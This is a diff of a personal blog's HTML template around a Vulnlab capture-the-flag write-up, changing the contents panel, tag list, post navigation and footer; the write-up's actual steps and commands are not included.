-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WEB"><span class="toc-text">WEB</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#GITEA"><span class="toc-text">GITEA</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-ellen-freeman"><span class="toc-text">Shell as ellen.freeman</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ellen-freeman-to-gale-dekarios"><span class="toc-text">ellen.freeman to gale.dekarios</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#SYSTEM"><span class="toc-text">SYSTEM</span></a></li></ol>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/windows/">#windows</a></li><li><a href="/tags/gitea/">#gitea</a></li><li><a href="/tags/ci-cd/">#ci/cd</a></li><li><a href="/tags/mremoteng/">#mremoteng</a></li><li><a href="/tags/pdf24/">#pdf24</a></li><li><a href="/tags/cve-2023-49147/">#cve-2023-49147</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/Bamboo-Vulnlab/" rel="prev"><small>Older</small><span>Bamboo - Vulnlab</span></a>
+          <a class="is-next" href="/CrackMapExec-and-NetExec-Cheat-Sheet/" rel="next"><small>Newer</small><span>NetExec Cheatsheet</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/Escape-Vulnlab/">Escape - Vulnlab</a><time datetime="2024-05-28T18:57:00.000Z">May 2024</time></li><li><a href="/Job-Vulnlab/">Job - Vulnlab</a><time datetime="2023-10-25T12:19:27.000Z">Oct 2023</time></li><li><a href="/Media-Vulnlab/">Media - Vulnlab</a><time datetime="2023-10-19T18:08:57.000Z">Oct 2023</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WEB"><span class="toc-text">WEB</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#GITEA"><span class="toc-text">GITEA</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-ellen-freeman"><span class="toc-text">Shell as ellen.freeman</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ellen-freeman-to-gale-dekarios"><span class="toc-text">ellen.freeman to gale.dekarios</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#SYSTEM"><span class="toc-text">SYSTEM</span></a></li></ol></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
+    <p>&copy; 2023–2027 serioton</p>
+    
   </div>
 </footer>
-<button class="to-top" type="button" data-to-top aria-label="Back to top">
-  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
-  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
-</button>
+<button class="to-top" type="button" data-to-top aria-label="Back to top"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg></button>
 
   <div class="search" data-search hidden
      data-index="/search.json"
@@ -389,7 +461,7 @@
 </div>
 
   
-<script src="/js/morpho.js" defer></script>
+<script src="/js/sumi.js" defer></script>
 
 
 
